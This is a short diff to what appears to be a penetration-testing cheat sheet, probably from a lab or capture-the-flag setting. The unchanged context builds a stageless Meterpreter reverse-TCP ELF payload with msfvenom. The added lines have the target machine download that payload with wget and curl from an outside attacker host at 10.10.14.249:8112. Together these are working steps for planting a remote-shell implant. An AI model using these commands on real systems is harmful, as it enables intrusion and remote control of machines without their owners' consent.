@@ -17,3 +17,7 @@
 ```
 #### Stageless linux-x64
 `msfvenom -p linux/x64/meterpreter_reverse_tcp LHOST=<ip> LPORT=<port> -f elf -o meter.elf`
+
+#### On target machine grab the stageless payload
+> wget http://10.10.14.249:8112/meter.elf
+> curl -o meter.elf http://10.10.14.249:8112/meter.elf
